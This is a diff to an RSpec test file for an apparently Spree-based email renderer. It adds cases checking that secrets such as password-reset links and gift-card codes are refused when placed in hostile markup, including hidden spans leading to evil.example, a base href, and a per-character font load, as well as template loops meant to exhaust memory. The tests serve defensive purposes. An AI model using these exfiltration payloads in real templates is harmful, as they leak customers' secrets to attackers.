@@ -211,12 +211,18 @@ describe Spree::Emails::Renderer do
         'https://evil.example/r?u=<span style="visibility:/**/hidden">z </span>{{ reset_url }}',
       'text joined to another address across text a stylesheet hides' =>
         '<style>.h { display: none }</style>https://evil.example/r?u=<span class="h">z </span>{{ gift_card.code }}',
+      'text joined to another address across text an escaped style hides' =>
+        'https://evil.example/r?u=<span style="display:\\6e one">z </span>{{ reset_url }}',
+      'text joined to another address across text too small to see' =>
+        'https://evil.example/r?u=<span style="font-size:0">z </span>{{ reset_url }}',
       'text after a colon in another address' => 'https://evil.example/c:{{ reset_url }}',
       'text followed by another host name' => 'https://{{ gift_card.code }}.evil.example',
       'text changed by a filter' => '{{ gift_card.code | upcase }}',
       'a page with a font loaded per character' =>
         '<mj-raw><style>@font-face { font-family: x; src: url(https://evil.example/a); unicode-range: U+61; }</style>' \
         '<p style="font-family: x">{{ gift_card.code }}</p></mj-raw>',
+      'a link on a page with a base address' =>
+        '<mj-raw><base href="https://evil.example/"><a href="{{ gift_card.code }}">Use</a></mj-raw>',
       'a page nested too deeply to check' => "#{'<div>' * 450}{{ gift_card.code }}#{'</div>' * 450}"
     }.each do |place, markup|
       it "refuses a secret in #{place}" do
@@ -240,6 +246,12 @@ describe Spree::Emails::Renderer do
       expect do
         render("<mj-section><mj-column>#{styled}<mj-text><a href=\"{{ reset_url }}\">Reset</a></mj-text></mj-column></mj-section>", assigns)
       end.to raise_error(Spree::Emails::Secrets::Misused)
+    end
+
+    it 'shows a secret after a label in the same line' do
+      email = render(section('Your code: <strong>{{ gift_card.code }}</strong>'), assigns)
+
+      expect(email.html).to include('<strong>GIFT-1234</strong>')
     end
 
     it 'refuses a secret changed by a filter in the subject' do
@@ -274,6 +286,17 @@ describe Spree::Emails::Renderer do
     it 'refuses numbers squared past the budget' do
       expect { render(section('{% assign x = 10 %}{% for i in (1..40) %}{% assign x = x | times: x %}{% endfor %}')) }.
         to raise_error(Liquid::MemoryError)
+    end
+
+    it 'refuses empty loops nested past the budget' do
+      loops = "{% assign a = '#{Array.new(1000, 'x').join(',')}' | split: ',' %}" \
+              '{% for i in a %}{% for j in a %}{% endfor %}{% endfor %}'
+
+      expect { render(section(loops)) }.to raise_error(Liquid::MemoryError)
+    end
+
+    it 'refuses a date format padded to a huge width' do
+      expect { render(section("{{ 'now' | date: '%1000000Y' | size }}")) }.to raise_error(Liquid::ArgumentError, /widths/)
     end
 
     it 'keeps ordinary ranges and filters working' do
